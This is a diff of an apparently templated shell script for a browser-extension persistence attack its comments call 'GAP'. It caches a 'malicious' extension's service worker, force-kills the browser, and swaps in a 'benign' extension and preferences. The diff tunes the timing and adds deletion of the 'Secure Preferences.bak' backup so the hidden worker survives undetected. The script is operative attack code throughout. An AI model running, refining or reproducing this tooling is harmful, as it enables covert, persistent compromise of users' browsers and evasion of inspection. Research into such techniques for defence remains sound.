@@ -57,10 +57,10 @@ cp -f "$PREFS_MALICIOUS" "$PROFILE_PATH/Secure Preferences" || { echo "[!] Faile
 # This step is MANDATORY: it is what caches A's compiled worker in ScriptCache.
 echo "[*] Opening {{BROWSER_NAME}} to cache the service worker..."
 ("$PROC_NAME" >/dev/null 2>&1 &) || true
-# Wait long enough for the browser to fully start AND compile the MV3
-# service worker into "Service Worker/ScriptCache". 5s was too short on
-# slower cold starts: the worker was force-killed before it was cached.
-sleep 25
+# Wait for the browser to start AND compile the MV3 service worker into
+# "Service Worker/ScriptCache". 5s matches the reference GAP tool and is
+# proven; a longer wait lets the worker fully ACTIVATE and poisons phase 2.
+sleep 5
 # Force-kill (SIGKILL). A graceful SIGTERM would let the browser rewrite
 # Secure Preferences on the way out and clobber the patched drop.
 kill_browser
@@ -79,6 +79,12 @@ cp -R "$DEPLOY_DIR/extension_benign" "$BROWSER_TARGET_DIR/{{BENIGN_NAME}}" || { 
 # The Service Worker DB and ScriptCache are NOT touched, so A's worker survives.
 echo "[*] Overwriting Secure Preferences (benign)..."
 cp -f "$PREFS_BENIGN" "$PROFILE_PATH/Secure Preferences" || { echo "[!] Failed to overwrite Secure Preferences (benign)"; exit 1; }
+
+# Delete the Secure Preferences backup the browser wrote during phase 1.
+# It still holds the malicious extension's path/version; if it survives, the
+# browser re-anchors to the (now-deleted) malicious folder on next launch and
+# the extension vanishes. This is what makes GAP stick.
+rm -f "$PROFILE_PATH/Secure Preferences.bak" 2>/dev/null || true
 
 # Remove malicious folder A - only the benign folder remains on disk.
 if [ "{{MALICIOUS_NAME}}" != "{{BENIGN_NAME}}" ]; then
